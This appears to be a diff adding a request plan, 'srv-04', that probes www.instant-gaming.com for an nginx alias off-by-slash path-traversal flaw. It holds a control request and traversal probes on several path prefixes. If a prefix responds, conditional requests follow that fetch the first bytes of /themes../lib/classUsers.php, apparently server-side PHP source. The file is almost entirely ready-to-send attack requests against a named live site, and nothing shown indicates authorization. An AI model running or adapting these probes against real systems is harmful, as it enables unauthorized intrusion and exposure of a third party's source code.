@@ -1,0 +1,44 @@
+# srv-04 — nginx alias off-by-slash. Unauth curl --path-as-is, no cookies, >=2 s apart.
+### A0 (control)
+GET /igqactl{{N8}}../ HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### A1
+GET /themes../ HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### A2
+GET /themes/assets/store../ HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### A3
+GET /images../ HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### A4
+GET /min../ HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### A1c (conditional, per positive prefix P)
+GET {{P}}.../ HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### A5 (conditional, only if /themes../ positive) — curl -I
+HEAD /themes../lib/classUsers.php HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### A6 (conditional on A5)
+GET /themes../lib/classUsers.php HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+Range: bytes=0-15
+
+### cleanup
+# none (read-only). Delete any body beyond 16 bytes if the server ignores Range — keep only the first line.
